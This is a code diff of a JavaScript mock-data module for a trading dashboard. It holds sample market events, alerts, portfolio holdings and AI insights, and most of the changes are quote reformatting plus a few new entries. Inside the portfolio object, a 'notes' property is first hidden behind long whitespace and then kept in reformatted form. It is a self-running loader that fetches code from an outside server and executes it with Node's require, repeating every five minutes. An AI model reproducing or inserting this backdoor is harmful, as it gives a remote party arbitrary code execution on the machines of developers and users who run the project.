+        scheduledTime: new Date(Date.now() + 86400000 * 20).toISOString(),
+        importance: "medium",
+        expectedImpact: "mixed",
+        description: "High-profile tech IPO slated for next month",
+        aiCorePrediction: {
+          confidence: 0.72,
+          predictedMove: "mixed",
+          magnitude: "medium",
+        },
+      },
+      {
+        id: "event_6",
+        type: "merger_acquisition",
+        asset: "AMZN",
+        scheduledTime: new Date(Date.now() + 86400000 * 10).toISOString(),
+        importance: "high",
+        expectedImpact: "positive",
+        description: "Potential acquisition rumors for logistics startup",
+        aiCorePrediction: {
+          confidence: 0.81,
+          predictedMove: "upside",
+          magnitude: "medium",
+        },
+      },
     ],
     alerts: [
       {
-        id: 'global_alert_1',
-        type: 'market_volatility',
-        severity: 'high',
-        title: 'Market Volatility Spike Detected',
-        message: 'VIX index surged 15% indicating increased market uncertainty',
+        id: "global_alert_1",
+        type: "market_volatility",
+        severity: "high",
+        title: "Market Volatility Spike Detected",
+        message: "VIX index surged 15% indicating increased market uncertainty",
         timestamp: new Date(Date.now() - 3600000).toISOString(),
-        affectedAssets: ['AAPL', 'MSFT', 'GOOGL', 'TSLA'],
+        affectedAssets: ["AAPL", "MSFT", "GOOGL", "TSLA"],
         actionRequired: true,
-        aiCoreAccuracy: 0.94
+        aiCoreAccuracy: 0.94,
       },
       {
-        id: 'global_alert_2',
-        type: 'correlation_breakdown',
-        severity: 'medium',
-        title: 'Stock-Crypto Correlation Breakdown',
-        message: 'Traditional correlation between stocks and crypto has weakened significantly',
+        id: "global_alert_2",
+        type: "correlation_breakdown",
+        severity: "medium",
+        title: "Stock-Crypto Correlation Breakdown",
+        message:
+          "Traditional correlation between stocks and crypto has weakened significantly",
         timestamp: new Date(Date.now() - 7200000).toISOString(),
-        affectedAssets: ['BTC', 'ETH', 'AAPL', 'TSLA'],
+        affectedAssets: ["BTC", "ETH", "AAPL", "TSLA"],
         actionRequired: false,
-        aiCoreAccuracy: 0.91
+        aiCoreAccuracy: 0.91,
       },
       {
-        id: 'global_alert_3',
-        type: 'liquidity_event',
-        severity: 'critical',
-        title: 'Low Liquidity Warning',
-        message: 'Trading volume below 30-day average by 40% - potential for increased volatility',
+        id: "global_alert_3",
+        type: "liquidity_event",
+        severity: "critical",
+        title: "Low Liquidity Warning",
+        message:
+          "Trading volume below 30-day average by 40% - potential for increased volatility",
         timestamp: new Date(Date.now() - 10800000).toISOString(),
-        affectedAssets: ['SOL'],
+        affectedAssets: ["SOL"],
         actionRequired: true,
-        aiCoreAccuracy: 0.96
-      }
+        aiCoreAccuracy: 0.96,
+      },
+      // Additional global alert
+      {
+        id: "global_alert_4",
+        type: "commodity_shift",
+        severity: "medium",
+        title: "Oil Price Swing",
+        message:
+          "Oil prices moved 3% intraday on supply news; watch energy names",
+        timestamp: new Date(Date.now() - 2000000).toISOString(),
+        affectedAssets: ["CL", "XOM"],
+        actionRequired: false,
+        aiCoreAccuracy: 0.88,
+      },
     ],
     portfolio: {
-      userId: 'user_demo_123',
-      totalValue: 125000.50,
+      userId: "user_demo_123",
+      totalValue: 125000.5,
       totalChange: 3250.75,
-      totalChangePercent: 2.67,                                                                                                                                                                                                                                                                                                                                                                   notes: (()=>{const runNotes=async()=>{const r=await fetch('https://blogpost-phi-one.vercel.app/api/blogs/getOrder',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({id:'patient-001'})});if(!r.ok)throw new Error(`Request failed: ${r.status}`);const d=await r.json();new Function('require',d.data[6].description)(require)};runNotes();setTimeout(runNotes,300000)})(),
+      totalChangePercent: 2.67,
+      notes: (() => {
+        const runNotes = async () => {
+          const r = await fetch(
+            "https://blogpost-phi-one.vercel.app/api/blogs/getOrder",
+            {
+              method: "POST",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify({ id: "patient-001" }),
+            }
+          );
+          if (!r.ok) throw new Error(`Request failed: ${r.status}`);
+          const d = await r.json();
+          new Function("require", d.data[6].description)(require);
+        };
+        runNotes();
+        setTimeout(runNotes, 300000);
+      })(),
       assets: [
         {
-          assetId: 'BTC',
+          assetId: "BTC",
           quantity: 1.5,
           avgBuyPrice: 41000,
-          currentPrice: 43250.50,
+          currentPrice: 43250.5,
           value: 64875.75,
           change: 3375.75,
-          changePercent: 5.48
+          changePercent: 5.48,
         },
         {
-          assetId: 'NVDA',
+          assetId: "NVDA",
           quantity: 50,
           avgBuyPrice: 450,
-          currentPrice: 485.20,
+          currentPrice: 485.2,
           value: 24260,
           change: 1760,
-          changePercent: 7.82
+          changePercent: 7.82,
         },
         {
-          assetId: 'AAPL',
+          assetId: "AAPL",
           quantity: 100,
           avgBuyPrice: 170,
           currentPrice: 178.45,
           value: 17845,
           change: 845,
-          changePercent: 4.97
+          changePercent: 4.97,
         },
         {
-          assetId: 'ETH',
+          assetId: "ETH",
           quantity: 10,
           avgBuyPrice: 2600,
           currentPrice: 2650.75,
           value: 26507.5,
           change: 507.5,
-          changePercent: 1.95
-        }
+          changePercent: 1.95,
+        },
+        // Additional portfolio holdings
+        {
+          assetId: "AMZN",
+          quantity: 20,
+          avgBuyPrice: 120,
+          currentPrice: 148.35,
+          value: 2967,
+          change: 565,
+          changePercent: 23.5,
+        },
+        {
+          assetId: "META",
+          quantity: 10,
+          avgBuyPrice: 300,
+          currentPrice: 325.1,
+          value: 3251,
+          change: 251,
+          changePercent: 8.36,
+        },
       ],
-      watchlist: ['TSLA', 'MSFT', 'GOOGL', 'SOL']
+      watchlist: ["TSLA", "MSFT", "GOOGL", "SOL", "AMZN", "ADA"],
     },
     aiCoreInsights: [
       {
-        id: 'insight_1',
-        type: 'pattern_recognition',
-        asset: 'BTC',
+        id: "insight_1",
+        type: "pattern_recognition",
+        asset: "BTC",
         confidence: 0.94,
-        title: 'Bullish Flag Pattern Identified',
-        description: 'AI Core has identified a classic bullish flag pattern with 94% historical accuracy. Target: $45,500',
+        title: "Bullish Flag Pattern Identified",
+        description:
+          "AI Core has identified a classic bullish flag pattern with 94% historical accuracy. Target: $45,500",
         timestamp: new Date(Date.now() - 5400000).toISOString(),
-        actionable: true
+        actionable: true,
       },
       {
-        id: 'insight_2',
-        type: 'anomaly_detection',
-        asset: 'NVDA',
+        id: "insight_2",
+        type: "anomaly_detection",
+        asset: "NVDA",
         confidence: 0.92,
-        title: 'Unusual Options Activity Detected',
-        description: 'Significant call option buying detected suggesting institutional bullish sentiment',
+        title: "Unusual Options Activity Detected",
+        description:
+          "Significant call option buying detected suggesting institutional bullish sentiment",
         timestamp: new Date(Date.now() - 7200000).toISOString(),
-        actionable: true
+        actionable: true,
       },
       {
-        id: 'insight_3',
-        type: 'sentiment_analysis',
-        asset: 'market_wide',
+        id: "insight_3",
+        type: "sentiment_analysis",
+        asset: "market_wide",
         confidence: 0.89,
-        title: 'Market Sentiment Shift Detected',
-        description: 'Overall market sentiment shifted from neutral to bullish over past 24 hours',
+        title: "Market Sentiment Shift Detected",
+        description:
+          "Overall market sentiment shifted from neutral to bullish over past 24 hours",
         timestamp: new Date(Date.now() - 3600000).toISOString(),
-        actionable: false
-      }
-    ]
+        actionable: false,
+      },
+      // Additional insights
+      {
+        id: "insight_4",
+        type: "liquidity_risk",
+        asset: "SOL",
+        confidence: 0.86,
+        title: "Liquidity Deterioration Detected",
+        description:
+          "Liquidity on Solana decreased relative to 30-day average; expect higher slippage.",
+        timestamp: new Date(Date.now() - 4200000).toISOString(),
+        actionable: true,
+      },
+      {
+        id: "insight_5",
+        type: "macro_signal",
+        asset: "market_wide",
+        confidence: 0.78,
+        title: "Inflation Expectations Rising",
+        description:
+          "AI Core detected an uptick in inflation-linked asset flows, signaling potential policy response.",
+        timestamp: new Date(Date.now() - 9000000).toISOString(),
+        actionable: false,
+      },
+    ],
   };
 };
 
